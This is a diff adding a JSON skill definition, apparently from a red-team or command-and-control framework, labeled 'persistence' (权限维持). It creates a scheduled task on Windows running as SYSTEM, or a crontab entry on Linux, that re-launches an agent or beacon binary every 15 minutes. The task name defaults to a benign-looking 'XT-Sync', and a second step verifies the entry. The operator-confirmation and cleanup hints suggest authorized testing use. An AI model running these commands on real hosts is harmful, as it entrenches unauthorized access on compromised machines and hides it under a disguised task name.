@@ -1,0 +1,44 @@
+{
+  "id": "persistence-setup",
+  "name": "权限维持",
+  "category": "persistence",
+  "risk": "normal",
+  "targets": "host",
+  "description": "在 Windows 上用计划任务、在 Linux 上用 crontab 落地周期执行的维持项，并立即验证是否写入成功。",
+  "when_to_use": "已取得稳定权限、需要保证会话在重启/换链后仍能回来时；落地前先与操作员确认命令内容。",
+  "requires": ["host.cmd"],
+  "params": {
+    "host_id": { "type": "string", "required": true, "description": "受控主机标识" },
+    "task_name": { "type": "string", "default": "XT-Sync", "description": "维持项名称（Windows 计划任务名 / Linux crontab 注释标记）" },
+    "command": {
+      "type": "string",
+      "required": true,
+      "description": "要周期执行的命令（Windows 例：C:\\Users\\Public\\agent.exe；Linux 例：/opt/agent/beacon）"
+    },
+    "interval_minutes": { "type": "integer", "default": 15, "description": "执行间隔（分钟）" },
+    "run_as": { "type": "string", "default": "SYSTEM", "description": "Windows 计划任务运行账户（SYSTEM 或域账户）" }
+  },
+  "steps": [
+    {
+      "id": "create",
+      "title": "创建维持项",
+      "type": "cmd",
+      "timeout_seconds": 180,
+      "command": {
+        "windows": "schtasks /create /tn \"$task_name\" /tr \"$command\" /sc minute /mo $interval_minutes /ru $run_as /f",
+        "linux": "(crontab -l 2>/dev/null | grep -v \"$task_name\"; echo \"*/$interval_minutes * * * * $command # $task_name\") | crontab -"
+      }
+    },
+    {
+      "id": "verify",
+      "title": "验证维持项",
+      "type": "cmd",
+      "timeout_seconds": 120,
+      "command": {
+        "windows": "schtasks /query /tn \"$task_name\" /fo LIST",
+        "linux": "crontab -l 2>/dev/null | grep \"$task_name\""
+      }
+    }
+  ],
+  "report_hint": "记录维持项名称、类型（计划任务/cron）、执行命令、运行账户、间隔、验证结果；提示收尾时用 cleanup 场景清除。"
+}
